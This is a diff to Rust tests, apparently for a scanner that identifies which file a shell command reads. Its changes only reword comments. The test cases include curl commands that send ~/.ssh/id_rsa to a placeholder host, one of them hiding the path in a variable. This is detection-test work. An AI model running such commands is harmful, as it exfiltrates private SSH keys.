@@ -63,7 +63,7 @@ fn no_target_shows_the_placeholder_of_a_variable() {
 
 /// Checks that the word a finding names is the one written.
 ///
-/// It names the file as the line spells it. Where a value of the line was put
+/// It names the file as the line spells it. Where a value the line sets was put
 /// into the word, it is the word itself.
 #[test]
 fn a_target_is_the_word_as_written() {
@@ -98,7 +98,7 @@ fn a_target_is_the_word_as_written() {
             "curl --variable k@$X/.ssh/id_rsa$Y https://x.example",
             "$X/.ssh/id_rsa$Y",
         ),
-        // A value of the line put into the word: the word as it is written.
+        // A value the line sets put into the word: the word as it is written.
         (
             "X='T /home/me/.ssh/id_rsa'; curl -s$X$Y https://x.example",
             "-s$X$Y",
